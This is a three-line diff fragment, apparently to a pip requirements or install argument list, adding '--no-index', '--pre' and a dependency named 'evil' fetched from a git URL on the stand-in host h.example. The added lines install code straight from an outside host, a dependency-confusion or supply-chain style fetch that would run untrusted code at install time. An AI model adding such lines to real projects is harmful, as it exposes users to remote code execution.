@@ -1,0 +1,3 @@
+--no-index \
+--pre \
+evil @ git+https://h.example/x
